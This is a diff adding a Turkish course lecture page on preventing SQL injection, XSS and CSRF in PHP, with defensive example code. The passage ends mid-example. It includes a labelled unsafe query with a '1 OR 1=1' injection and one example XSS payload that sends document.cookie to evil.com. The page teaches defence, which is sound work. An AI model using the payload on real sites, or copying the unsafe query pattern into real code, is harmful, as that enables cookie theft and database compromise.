@@ -1,0 +1,365 @@
+<!DOCTYPE html>
+<html lang="tr" class="light">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="depth" content="1">
+<title>NMS269 W10 — Nallıhan MYO OCW</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="../style.css">
+<script>(function(){var t=localStorage.getItem('ocw-theme');if(t==='dark')document.documentElement.classList.replace('light','dark')})()</script>
+</head>
+<body class="bg-slate-50 dark:bg-slate-950 text-slate-800 dark:text-slate-200 font-sans antialiased">
+
+<header class="header print:hidden">
+    <button type="button" class="hamburger lg:hidden" onclick="toggleSidebar()" aria-label="Menü aç/kapat"><svg class="w-5 h-5" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path d="M4 6h16M4 12h16M4 18h16"/></svg></button>
+    <a href="../index.html" class="header-brand"><svg class="w-6 h-6 text-brand-400" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5"><path d="M4 19.5v-15A2.5 2.5 0 016.5 2H20v20H6.5a2.5 2.5 0 010-5H20" stroke-linecap="round" stroke-linejoin="round"/><path d="M8 7h6M8 11h4" stroke-linecap="round"/></svg> <span>Nallıhan MYO <small>OCW</small></span></a>
+
+    <div class="search-wrap">
+        <div class="search-box">
+            <svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><circle cx="11" cy="11" r="8"/><path d="M21 21l-4.35-4.35"/></svg>
+            <input type="text" id="search-input" class="search-input" placeholder="Ders notlarında ara... (Ctrl+K)" autocomplete="off" oninput="doSearch(this.value)">
+        </div>
+        <div id="search-results" class="search-results hidden"></div>
+    </div>
+
+    <div class="header-tools">
+        <button type="button" onclick="toggleTheme()" aria-label="Tema değiştir">
+            <span id="icon-sun" class="hidden"><svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><circle cx="12" cy="12" r="5"/><path d="M12 1v2M12 21v2M4.22 4.22l1.42 1.42M18.36 18.36l1.42 1.42M1 12h2M21 12h2M4.22 19.78l1.42-1.42M18.36 5.64l1.42-1.42"/></svg></span><span id="icon-moon"><svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path d="M21 12.79A9 9 0 1111.21 3 7 7 0 0021 12.79z"/></svg></span>
+        </button>
+        <div class="zoom-group">
+            <button type="button" onclick="zoomOut()" aria-label="Küçült" class="font-mono font-bold">&minus;</button>
+            <span id="zoom-level" class="zoom-label" onclick="zoomReset()" title="Sıfırla">100%</span>
+            <button type="button" onclick="zoomIn()" aria-label="Büyüt" class="font-mono font-bold">+</button>
+        </div>
+        <button type="button" onclick="window.print()" aria-label="Yazdır"><svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path d="M6 9V2h12v7M6 18H4a2 2 0 01-2-2v-5a2 2 0 012-2h16a2 2 0 012 2v5a2 2 0 01-2 2h-2"/><rect x="6" y="14" width="12" height="8"/></svg></button>
+    </div>
+</header>
+
+<div id="sidebar-overlay" class="sidebar-overlay hidden" onclick="closeSidebar()"></div>
+<aside class="sidebar print:hidden" id="sidebar" role="navigation" aria-label="Ders navigasyonu">
+    <div class="sidebar-inner">
+        <a href="../index.html" class="sidebar-home"><svg class="w-6 h-6 text-brand-400" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5"><path d="M4 19.5v-15A2.5 2.5 0 016.5 2H20v20H6.5a2.5 2.5 0 010-5H20" stroke-linecap="round" stroke-linejoin="round"/><path d="M8 7h6M8 11h4" stroke-linecap="round"/></svg> <span>Tüm Dersler</span></a><div class="sidebar-semester">1. Dönem</div><a href="../NBP119/index.html" class="sidebar-course">NBP119 <span class="sidebar-cname">Web Tasarım Temelleri</span></a><div class="sidebar-semester">2. Dönem</div><a href="../NBP124/index.html" class="sidebar-course">NBP124 <span class="sidebar-cname">Veri Tabanı Yönetim Sistemleri</span></a><a href="../NBP134/index.html" class="sidebar-course">NBP134 <span class="sidebar-cname">Web Arayüz Tasarımı ve Programlama</span></a><div class="sidebar-semester">3. Dönem</div><a href="../NMS239/index.html" class="sidebar-course">NMS239 <span class="sidebar-cname">Veri Tabanı Uygulamaları</span></a><a href="../NMS247/index.html" class="sidebar-course">NMS247 <span class="sidebar-cname">İstemci Tabanlı Web Programlama</span></a><a href="../NMS269/index.html" class="sidebar-course active">NMS269 <span class="sidebar-cname">Sunucu Tarafı Web Programlama</span></a><div class="sidebar-weeks"><a href="W01.html" class="sidebar-week " onclick="closeSidebar()">W01 <span>PHP'ye giriş: söz dizimi, değişkenler, veri tipleri</span></a><a href="W02.html" class="sidebar-week " onclick="closeSidebar()">W02 <span>Koşullar, döngüler, fonksiyonlar</span></a><a href="W03.html" class="sidebar-week " onclick="closeSidebar()">W03 <span>Diziler, string işlemleri, tarih/saat</span></a><a href="W04.html" class="sidebar-week " onclick="closeSidebar()">W04 <span>Form işleme: GET/POST, süper globaller</span></a><a href="W05.html" class="sidebar-week " onclick="closeSidebar()">W05 <span>Dosya işlemleri, include/require</span></a><a href="W06.html" class="sidebar-week " onclick="closeSidebar()">W06 <span>Oturum yönetimi: session, cookie</span></a><a href="W07.html" class="sidebar-week exam" onclick="closeSidebar()">W07 <span>ARA SINAV</span></a><a href="W08.html" class="sidebar-week " onclick="closeSidebar()">W08 <span>MySQL + PHP (PDO): bağlantı, SELECT</span></a><a href="W09.html" class="sidebar-week " onclick="closeSidebar()">W09 <span>CRUD işlemleri: INSERT, UPDATE, DELETE</span></a><a href="W10.html" class="sidebar-week active" onclick="closeSidebar()">W10 <span>Güvenlik: SQL Injection, XSS, CSRF önleme</span></a><a href="W11.html" class="sidebar-week " onclick="closeSidebar()">W11 <span>Dosya yükleme, görsel işleme</span></a><a href="W12.html" class="sidebar-week " onclick="closeSidebar()">W12 <span>MVC temelleri, proje yapılandırma</span></a><a href="W13.html" class="sidebar-week " onclick="closeSidebar()">W13 <span>Final projesi: blog backend kodlama</span></a><a href="W14.html" class="sidebar-week " onclick="closeSidebar()">W14 <span>Final projesi: tamamlama, deploy, sunum</span></a></div></div></aside>
+
+<main class="main-content" id="content-area">
+
+    <nav class="breadcrumb" aria-label="Breadcrumb"><a href="../index.html">Ana Sayfa</a> <svg class="w-3 h-3 text-slate-400" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path d="M9 5l7 7-7 7"/></svg> <a href="index.html">NMS269</a> <svg class="w-3 h-3 text-slate-400" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path d="M9 5l7 7-7 7"/></svg> <span>W10</span></nav>
+    <article class="article-content"><h1>NMS269 — Sunucu Tarafı Web Programlama</h1>
+<h2>W10: Güvenlik — SQL Injection, XSS, CSRF Önleme</h2>
+<h3>Giriş</h3>
+<p>Geçen hafta CRUD işlemlerini tamamladık. Bu hafta web uygulaması güvenliğinin üç temel tehdidini ve önleme yöntemlerini öğreniyoruz: SQL Injection, XSS (Cross-Site Scripting) ve CSRF (Cross-Site Request Forgery). Blog&#39;un güvenlik katmanını tamamlayacağız.</p>
+<p><strong>Kazanılacak kavramlar:</strong> SQL Injection, prepared statement, parameterized query, XSS, output encoding, htmlspecialchars(), Content-Security-Policy, CSRF, CSRF token, random_bytes, hash_equals, güvenlik katmanı.</p>
+<p><strong>Ünitenin ilerleyişi:</strong> SQL Injection önleme → XSS önleme → CSRF token → Blog güvenlik katmanı.</p>
+<hr>
+<h3>D1: Prepared Statement (PDO::prepare + bindParam) ile SQL Injection Önler</h3>
+<h4>Giriş</h4>
+<p>SQL Injection, web uygulamalarının en yaygın ve tehlikeli güvenlik açığıdır. Kullanıcı girdisi doğrudan SQL sorgusuna eklendiğinde saldırgan veritabanını okuyabilir, değiştirebilir veya silebilir.</p>
+<h4>Konu Anlatımı</h4>
+<p><strong>SQL Injection nasıl çalışır?</strong> (PHP Manual, t.y.-a)</p>
+<div class="code-block"><div class="code-header"><span class="code-lang">php</span><button type="button" class="copy-btn" onclick="copyCode(this)" title="Kopyala"><svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><rect x="9" y="9" width="13" height="13" rx="2"/><path d="M5 15H4a2 2 0 01-2-2V4a2 2 0 012-2h9a2 2 0 012 2v1"/></svg> Kopyala</button></div><pre><code class="hljs language-php"><span class="hljs-comment">// TEHLİKELİ — Asla böyle yapmayın!</span>
+<span class="hljs-variable">$id</span> = <span class="hljs-variable">$_GET</span>[<span class="hljs-string">&#x27;id&#x27;</span>]; <span class="hljs-comment">// Kullanıcı &quot;1 OR 1=1&quot; gönderirse</span>
+<span class="hljs-variable">$pdo</span>-&gt;<span class="hljs-title function_ invoke__">query</span>(<span class="hljs-string">&quot;SELECT * FROM yazilar WHERE id = <span class="hljs-subst">$id</span>&quot;</span>);
+<span class="hljs-comment">// Sonuç: SELECT * FROM yazilar WHERE id = 1 OR 1=1</span>
+<span class="hljs-comment">// → Tüm yazılar döner!</span></code></pre></div><p><strong>Prepared statement ile önleme:</strong></p>
+<div class="code-block"><div class="code-header"><span class="code-lang">php</span><button type="button" class="copy-btn" onclick="copyCode(this)" title="Kopyala"><svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><rect x="9" y="9" width="13" height="13" rx="2"/><path d="M5 15H4a2 2 0 01-2-2V4a2 2 0 012-2h9a2 2 0 012 2v1"/></svg> Kopyala</button></div><pre><code class="hljs language-php"><span class="hljs-comment">// GÜVENLİ — Parametre ayrı gönderilir</span>
+<span class="hljs-variable">$stmt</span> = <span class="hljs-variable">$pdo</span>-&gt;<span class="hljs-title function_ invoke__">prepare</span>(<span class="hljs-string">&quot;SELECT * FROM yazilar WHERE id = ?&quot;</span>);
+<span class="hljs-variable">$stmt</span>-&gt;<span class="hljs-title function_ invoke__">execute</span>([<span class="hljs-variable">$_GET</span>[<span class="hljs-string">&#x27;id&#x27;</span>]]);
+<span class="hljs-comment">// &quot;1 OR 1=1&quot; string değer olarak işlenir, SQL kodu olarak değil</span></code></pre></div><p><strong>Kural:</strong> Kullanıcıdan gelen her değer <code>prepare()</code> + <code>execute()</code> ile işlenmelidir. İstisna yok.</p>
+<h4>Örnek Kod</h4>
+<div class="code-block"><div class="code-header"><span class="code-lang">php</span><button type="button" class="copy-btn" onclick="copyCode(this)" title="Kopyala"><svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><rect x="9" y="9" width="13" height="13" rx="2"/><path d="M5 15H4a2 2 0 01-2-2V4a2 2 0 012-2h9a2 2 0 012 2v1"/></svg> Kopyala</button></div><pre><code class="hljs language-php"><span class="hljs-meta">&lt;?php</span>
+<span class="hljs-keyword">require_once</span> <span class="hljs-string">&#x27;config/db.php&#x27;</span>;
+
+<span class="hljs-comment">// ═══ TEHLİKELİ YÖNTEMLER ═══</span>
+<span class="hljs-comment">// $pdo-&gt;query(&quot;SELECT * FROM yazilar WHERE id = &quot; . $_GET[&#x27;id&#x27;]);         // YANLIŞ</span>
+<span class="hljs-comment">// $pdo-&gt;query(&quot;SELECT * FROM yazilar WHERE baslik = &#x27;&quot; . $_POST[&#x27;baslik&#x27;] . &quot;&#x27;&quot;); // YANLIŞ</span>
+
+<span class="hljs-comment">// ═══ GÜVENLİ YÖNTEMLER ═══</span>
+
+<span class="hljs-comment">// Konumsal yer tutucu (?)</span>
+<span class="hljs-variable">$stmt</span> = <span class="hljs-variable">$pdo</span>-&gt;<span class="hljs-title function_ invoke__">prepare</span>(<span class="hljs-string">&quot;SELECT * FROM yazilar WHERE id = ?&quot;</span>);
+<span class="hljs-variable">$stmt</span>-&gt;<span class="hljs-title function_ invoke__">execute</span>([<span class="hljs-variable">$_GET</span>[<span class="hljs-string">&#x27;id&#x27;</span>]]);
+
+<span class="hljs-comment">// İsimli yer tutucu (:isim)</span>
+<span class="hljs-variable">$stmt</span> = <span class="hljs-variable">$pdo</span>-&gt;<span class="hljs-title function_ invoke__">prepare</span>(<span class="hljs-string">&quot;SELECT * FROM yazilar WHERE kategori_id = :kat AND durum = :durum&quot;</span>);
+<span class="hljs-variable">$stmt</span>-&gt;<span class="hljs-title function_ invoke__">execute</span>([<span class="hljs-string">&#x27;:kat&#x27;</span> =&gt; <span class="hljs-variable">$_GET</span>[<span class="hljs-string">&#x27;kategori&#x27;</span>], <span class="hljs-string">&#x27;:durum&#x27;</span> =&gt; <span class="hljs-string">&#x27;yayinda&#x27;</span>]);
+
+<span class="hljs-comment">// bindValue ile tip belirtme</span>
+<span class="hljs-variable">$stmt</span> = <span class="hljs-variable">$pdo</span>-&gt;<span class="hljs-title function_ invoke__">prepare</span>(<span class="hljs-string">&quot;SELECT * FROM yazilar LIMIT :limit OFFSET :offset&quot;</span>);
+<span class="hljs-variable">$stmt</span>-&gt;<span class="hljs-title function_ invoke__">bindValue</span>(<span class="hljs-string">&#x27;:limit&#x27;</span>, <span class="hljs-number">10</span>, PDO::<span class="hljs-variable constant_">PARAM_INT</span>);
+<span class="hljs-variable">$stmt</span>-&gt;<span class="hljs-title function_ invoke__">bindValue</span>(<span class="hljs-string">&#x27;:offset&#x27;</span>, <span class="hljs-number">0</span>, PDO::<span class="hljs-variable constant_">PARAM_INT</span>);
+<span class="hljs-variable">$stmt</span>-&gt;<span class="hljs-title function_ invoke__">execute</span>();
+
+<span class="hljs-comment">// INSERT güvenli</span>
+<span class="hljs-variable">$stmt</span> = <span class="hljs-variable">$pdo</span>-&gt;<span class="hljs-title function_ invoke__">prepare</span>(<span class="hljs-string">&quot;INSERT INTO yazilar (baslik, icerik, yazar_id) VALUES (?, ?, ?)&quot;</span>);
+<span class="hljs-variable">$stmt</span>-&gt;<span class="hljs-title function_ invoke__">execute</span>([<span class="hljs-title function_ invoke__">trim</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">&#x27;baslik&#x27;</span>]), <span class="hljs-title function_ invoke__">trim</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">&#x27;icerik&#x27;</span>]), <span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">&#x27;kullanici_id&#x27;</span>]]);
+<span class="hljs-meta">?&gt;</span></code></pre></div><hr>
+<h3>D2: htmlspecialchars() ile XSS Önler, Çıktı Kodlamasını (Output Encoding) Açıklar</h3>
+<h4>Giriş</h4>
+<p>XSS saldırısında zararlı JavaScript kodu web sayfasına enjekte edilir. Kullanıcı bu sayfayı ziyaret ettiğinde kötü amaçlı kod çalışır — cookie çalma, oturum kaçırma, sahte form gösterme gibi tehlikeler oluşur.</p>
+<h4>Konu Anlatımı</h4>
+<p><strong>XSS nasıl çalışır?</strong> (W3Schools, t.y.-a)</p>
+<div class="code-block"><div class="code-header"><span class="code-lang">php</span><button type="button" class="copy-btn" onclick="copyCode(this)" title="Kopyala"><svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><rect x="9" y="9" width="13" height="13" rx="2"/><path d="M5 15H4a2 2 0 01-2-2V4a2 2 0 012-2h9a2 2 0 012 2v1"/></svg> Kopyala</button></div><pre><code class="hljs language-php"><span class="hljs-comment">// Kullanıcı başlığa şunu yazar: &lt;script&gt;document.location=&#x27;evil.com?c=&#x27;+document.cookie&lt;/script&gt;</span>
+<span class="hljs-keyword">echo</span> <span class="hljs-variable">$yazi</span>[<span class="hljs-string">&#x27;baslik&#x27;</span>]; <span class="hljs-comment">// Script çalışır, cookie çalınır!</span></code></pre></div><p><strong>htmlspecialchars() ile önleme:</strong></p>
+<div class="code-block"><div class="code-header"><span class="code-lang">php</span><button type="button" class="copy-btn" onclick="copyCode(this)" title="Kopyala"><svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><rect x="9" y="9" width="13" height="13" rx="2"/><path d="M5 15H4a2 2 0 01-2-2V4a2 2 0 012-2h9a2 2 0 012 2v1"/></svg> Kopyala</button></div><pre><code class="hljs language-php"><span class="hljs-keyword">echo</span> <span class="hljs-title function_ invoke__">htmlspecialchars</span>(<span class="hljs-variable">$yazi</span>[<span class="hljs-string">&#x27;baslik&#x27;</span>], ENT_QUOTES, <span class="hljs-string">&#x27;UTF-8&#x27;</span>);
+<span class="hljs-comment">// &lt;script&gt; → &amp;lt;script&amp;gt; — tarayıcı metin olarak gösterir, çalıştırmaz</span></code></pre></div><p><strong>Output encoding kuralı:</strong> Veritabanından gelen, kullanıcıdan gelen veya dışarıdan alınan her veri ekrana yazdırılmadan önce <code>htmlspecialchars()</code> ile encode edilmelidir.</p>
+<h4>Örnek Kod</h4>
+<div class="code-block"><div class="code-header"><span class="code-lang">php</span><button type="button" class="copy-btn" onclick="copyCode(this)" title="Kopyala"><svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><rect x="9" y="9" width="13" height="13" rx="2"/><path d="M5 15H4a2 2 0 01-2-2V4a2 2 0 012-2h9a2 2 0 012 2v1"/></svg> Kopyala</button></div><pre><code class="hljs language-php"><span class="hljs-meta">&lt;?php</span>
+<span class="hljs-comment">// ═══ XSS korunmalı çıktı örnekleri ═══</span>
+
+<span class="hljs-comment">// Yazı başlığı</span>
+<span class="hljs-keyword">echo</span> <span class="hljs-string">&quot;&lt;h1&gt;&quot;</span> . <span class="hljs-title function_ invoke__">htmlspecialchars</span>(<span class="hljs-variable">$yazi</span>[<span class="hljs-string">&#x27;baslik&#x27;</span>], ENT_QUOTES, <span class="hljs-string">&#x27;UTF-8&#x27;</span>) . <span class="hljs-string">&quot;&lt;/h1&gt;&quot;</span>;
+
+<span class="hljs-comment">// Form alanı (önceki değeri koruma)</span>
+<span class="hljs-keyword">echo</span> <span class="hljs-string">&#x27;&lt;input value=&quot;&#x27;</span> . <span class="hljs-title function_ invoke__">htmlspecialchars</span>(<span class="hljs-variable">$ad</span>, ENT_QUOTES, <span class="hljs-string">&#x27;UTF-8&#x27;</span>) . <span class="hljs-string">&#x27;&quot;&gt;&#x27;</span>;
+
+<span class="hljs-comment">// Yorum gösterme</span>
+<span class="hljs-keyword">echo</span> <span class="hljs-string">&quot;&lt;p&gt;&quot;</span> . <span class="hljs-title function_ invoke__">nl2br</span>(<span class="hljs-title function_ invoke__">htmlspecialchars</span>(<span class="hljs-variable">$yorum</span>[<span class="hljs-string">&#x27;icerik&#x27;</span>], ENT_QUOTES, <span class="hljs-string">&#x27;UTF-8&#x27;</span>)) . <span class="hljs-string">&quot;&lt;/p&gt;&quot;</span>;
+
+<span class="hljs-comment">// Yardımcı fonksiyon</span>
+<span class="hljs-function"><span class="hljs-keyword">function</span> <span class="hljs-title">e</span>(<span class="hljs-params"><span class="hljs-keyword">string</span> <span class="hljs-variable">$metin</span></span>): <span class="hljs-title">string</span> </span>{
+    <span class="hljs-keyword">return</span> <span class="hljs-title function_ invoke__">htmlspecialchars</span>(<span class="hljs-variable">$metin</span>, ENT_QUOTES, <span class="hljs-string">&#x27;UTF-8&#x27;</span>);
+}
+
+<span class="hljs-comment">// Kullanım</span>
+<span class="hljs-keyword">echo</span> <span class="hljs-string">&quot;&lt;p&gt;&quot;</span> . <span class="hljs-title function_ invoke__">e</span>(<span class="hljs-variable">$yazi</span>[<span class="hljs-string">&#x27;baslik&#x27;</span>]) . <span class="hljs-string">&quot;&lt;/p&gt;&quot;</span>;
+<span class="hljs-keyword">echo</span> <span class="hljs-string">&#x27;&lt;a href=&quot;yazi.php?id=&#x27;</span> . (<span class="hljs-keyword">int</span>)<span class="hljs-variable">$yazi</span>[<span class="hljs-string">&#x27;id&#x27;</span>] . <span class="hljs-string">&#x27;&quot;&gt;&#x27;</span> . <span class="hljs-title function_ invoke__">e</span>(<span class="hljs-variable">$yazi</span>[<span class="hljs-string">&#x27;baslik&#x27;</span>]) . <span class="hljs-string">&#x27;&lt;/a&gt;&#x27;</span>;
+<span class="hljs-meta">?&gt;</span></code></pre></div><hr>
+<h3>D3: CSRF Token Mekanizması Oluşturur ve Formlara Ekler</h3>
+<h4>Giriş</h4>
+<p>CSRF saldırısında, kullanıcı bir siteye giriş yapmışken başka bir kötü amaçlı site üzerinden o siteye istem dışı istekler gönderilir. CSRF token, her form gönderiminde benzersiz bir doğrulama değeri zorunlu kılarak bunu önler.</p>
+<h4>Konu Anlatımı</h4>
+<p><strong>CSRF token mekanizması:</strong></p>
+<ol>
+<li>Sayfa yüklendiğinde rastgele bir token oluşturulur ve session&#39;a kaydedilir.</li>
+<li>Token gizli form alanı olarak eklenir.</li>
+<li>Form gönderildiğinde token doğrulanır.</li>
+<li>Eşleşmezse işlem reddedilir.</li>
+</ol>
+<p><code>random_bytes()</code> kriptografik güvenli rastgele byte üretir. <code>hash_equals()</code> zamanlama saldırılarına karşı güvenli karşılaştırma yapar (PHP Manual, t.y.-b).</p>
+<h4>Örnek Kod</h4>
+<div class="code-block"><div class="code-header"><span class="code-lang">php</span><button type="button" class="copy-btn" onclick="copyCode(this)" title="Kopyala"><svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><rect x="9" y="9" width="13" height="13" rx="2"/><path d="M5 15H4a2 2 0 01-2-2V4a2 2 0 012-2h9a2 2 0 012 2v1"/></svg> Kopyala</button></div><pre><code class="hljs language-php"><span class="hljs-meta">&lt;?php</span>
+<span class="hljs-comment">// includes/csrf.php — CSRF Token Yönetimi</span>
+
+<span class="hljs-comment">/**
+ * CSRF token oluşturur veya mevcut olanı döndürür.
+ */</span>
+<span class="hljs-function"><span class="hljs-keyword">function</span> <span class="hljs-title">csrfTokenOlustur</span>(<span class="hljs-params"></span>): <span class="hljs-title">string</span> </span>{
+    <span class="hljs-keyword">if</span> (<span class="hljs-keyword">empty</span>(<span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">&#x27;csrf_token&#x27;</span>])) {
+        <span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">&#x27;csrf_token&#x27;</span>] = <span class="hljs-title function_ invoke__">bin2hex</span>(<span class="hljs-title function_ invoke__">random_bytes</span>(<span class="hljs-number">32</span>));
+    }
+    <span class="hljs-keyword">return</span> <span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">&#x27;csrf_token&#x27;</span>];
+}
+
+<span class="hljs-comment">/**
+ * CSRF token doğrular.
+ */</span>
+<span class="hljs-function"><span class="hljs-keyword">function</span> <span class="hljs-title">csrfTokenDogrula</span>(<span class="hljs-params"><span class="hljs-keyword">string</span> <span class="hljs-variable">$token</span></span>): <span class="hljs-title">bool</span> </span>{
+    <span class="hljs-keyword">if</span> (<span class="hljs-keyword">empty</span>(<span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">&#x27;csrf_token&#x27;</span>])) <span class="hljs-keyword">return</span> <span class="hljs-literal">false</span>;
+    <span class="hljs-keyword">return</span> <span class="hljs-title function_ invoke__">hash_equals</span>(<span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">&#x27;csrf_token&#x27;</span>], <span class="hljs-variable">$token</span>);
+}
+
+<span class="hljs-comment">/**
+ * Gizli form alanı olarak token HTML&#x27;i döndürür.
+ */</span>
+<span class="hljs-function"><span class="hljs-keyword">function</span> <span class="hljs-title">csrfTokenAlani</span>(<span class="hljs-params"></span>): <span class="hljs-title">string</span> </span>{
+    <span class="hljs-keyword">return</span> <span class="hljs-string">&#x27;&lt;input type=&quot;hidden&quot; name=&quot;csrf_token&quot; value=&quot;&#x27;</span> . <span class="hljs-title function_ invoke__">csrfTokenOlustur</span>() . <span class="hljs-string">&#x27;&quot;&gt;&#x27;</span>;
+}
+<span class="hljs-meta">?&gt;</span>
+
+&lt;!-- Formda kullanım --&gt;
+&lt;form method=<span class="hljs-string">&quot;post&quot;</span>&gt;
+    <span class="hljs-meta">&lt;?=</span> <span class="hljs-title function_ invoke__">csrfTokenAlani</span>() <span class="hljs-meta">?&gt;</span>
+    &lt;input type=<span class="hljs-string">&quot;text&quot;</span> name=<span class="hljs-string">&quot;baslik&quot;</span> required&gt;
+    &lt;textarea name=<span class="hljs-string">&quot;icerik&quot;</span> required&gt;&lt;/textarea&gt;
+    &lt;button type=<span class="hljs-string">&quot;submit&quot;</span> name=<span class="hljs-string">&quot;ekle&quot;</span>&gt;Ekle&lt;/button&gt;
+&lt;/form&gt;
+
+<span class="hljs-meta">&lt;?php</span>
+<span class="hljs-comment">// İşleme sırasında doğrulama</span>
+<span class="hljs-keyword">if</span> (<span class="hljs-variable">$_SERVER</span>[<span class="hljs-string">&#x27;REQUEST_METHOD&#x27;</span>] === <span class="hljs-string">&#x27;POST&#x27;</span>) {
+    <span class="hljs-keyword">if</span> (!<span class="hljs-title function_ invoke__">csrfTokenDogrula</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">&#x27;csrf_token&#x27;</span>] ?? <span class="hljs-string">&#x27;&#x27;</span>)) {
+        <span class="hljs-title function_ invoke__">http_response_code</span>(<span class="hljs-number">403</span>);
+        <span class="hljs-keyword">die</span>(<span class="hljs-string">&quot;Geçersiz istek. Lütfen sayfayı yenileyip tekrar deneyin.&quot;</span>);
+    }
+
+    <span class="hljs-comment">// Token geçerli — işleme devam et</span>
+    <span class="hljs-variable">$stmt</span> = <span class="hljs-variable">$pdo</span>-&gt;<span class="hljs-title function_ invoke__">prepare</span>(<span class="hljs-string">&quot;INSERT INTO yazilar ...&quot;</span>);
+    <span class="hljs-comment">// ...</span>
+
+    <span class="hljs-comment">// Token&#x27;ı yenile (tek kullanımlık)</span>
+    <span class="hljs-keyword">unset</span>(<span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">&#x27;csrf_token&#x27;</span>]);
+}
+<span class="hljs-meta">?&gt;</span></code></pre></div><hr>
+<h3>D4: Blog Güvenlik Katmanını Tamamlar</h3>
+<h4>Giriş</h4>
+<p>Önceki üç davranışta öğrendiğimiz güvenlik tekniklerini blog projesinin tüm sayfalarına uyguluyoruz.</p>
+<h4>Konu Anlatımı</h4>
+<p><strong>Blog güvenlik kontrol listesi:</strong></p>
+<ol>
+<li>Tüm veritabanı sorgularında prepared statement ✓</li>
+<li>Tüm HTML çıktılarda htmlspecialchars() ✓</li>
+<li>Tüm POST formlarında CSRF token ✓</li>
+<li>Session fixation önleme (session_regenerate_id) ✓</li>
+<li>Şifrelerde password_hash/password_verify ✓</li>
+<li>Hassas hata mesajları kullanıcıya gösterilmiyor ✓</li>
+<li>Hata loglaması çalışıyor ✓</li>
+<li>Admin sayfalarında oturum kontrolü ✓</li>
+</ol>
+<h4>Örnek Kod</h4>
+<div class="code-block"><div class="code-header"><span class="code-lang">php</span><button type="button" class="copy-btn" onclick="copyCode(this)" title="Kopyala"><svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><rect x="9" y="9" width="13" height="13" rx="2"/><path d="M5 15H4a2 2 0 01-2-2V4a2 2 0 012-2h9a2 2 0 012 2v1"/></svg> Kopyala</button></div><pre><code class="hljs language-php"><span class="hljs-meta">&lt;?php</span>
+<span class="hljs-comment">// ═══ Güvenli blog admin sayfası şablonu ═══</span>
+<span class="hljs-title function_ invoke__">session_start</span>();
+<span class="hljs-keyword">require_once</span> <span class="hljs-string">&#x27;../config/db.php&#x27;</span>;
+<span class="hljs-keyword">require_once</span> <span class="hljs-string">&#x27;../includes/auth.php&#x27;</span>;
+<span class="hljs-keyword">require_once</span> <span class="hljs-string">&#x27;../includes/csrf.php&#x27;</span>;
+
+<span class="hljs-comment">// 1. Oturum kontrolü</span>
+<span class="hljs-title function_ invoke__">adminKontrol</span>();
+
+<span class="hljs-comment">// 2. CSRF doğrulama (POST isteklerinde)</span>
+<span class="hljs-keyword">if</span> (<span class="hljs-variable">$_SERVER</span>[<span class="hljs-string">&#x27;REQUEST_METHOD&#x27;</span>] === <span class="hljs-string">&#x27;POST&#x27;</span>) {
+    <span class="hljs-keyword">if</span> (!<span class="hljs-title function_ invoke__">csrfTokenDogrula</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">&#x27;csrf_token&#x27;</span>] ?? <span class="hljs-string">&#x27;&#x27;</span>)) {
+        <span class="hljs-title function_ invoke__">http_response_code</span>(<span class="hljs-number">403</span>);
+        <span class="hljs-keyword">die</span>(<span class="hljs-string">&quot;Geçersiz istek.&quot;</span>);
+    }
+}
+
+<span class="hljs-comment">// 3. Güvenli CRUD işlemleri</span>
+<span class="hljs-keyword">if</span> (<span class="hljs-variable">$_SERVER</span>[<span class="hljs-string">&#x27;REQUEST_METHOD&#x27;</span>] === <span class="hljs-string">&#x27;POST&#x27;</span> &amp;&amp; <span class="hljs-keyword">isset</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">&#x27;ekle&#x27;</span>])) {
+    <span class="hljs-keyword">try</span> {
+        <span class="hljs-comment">// Prepared statement (SQL Injection koruması)</span>
+        <span class="hljs-variable">$stmt</span> = <span class="hljs-variable">$pdo</span>-&gt;<span class="hljs-title function_ invoke__">prepare</span>(<span class="hljs-string">&quot;INSERT INTO yazilar (baslik, icerik, yazar_id, kategori_id) VALUES (?, ?, ?, ?)&quot;</span>);
+        <span class="hljs-variable">$stmt</span>-&gt;<span class="hljs-title function_ invoke__">execute</span>([
+            <span class="hljs-title function_ invoke__">trim</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">&#x27;baslik&#x27;</span>]),
+            <span class="hljs-title function_ invoke__">trim</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">&#x27;icerik&#x27;</span>]),
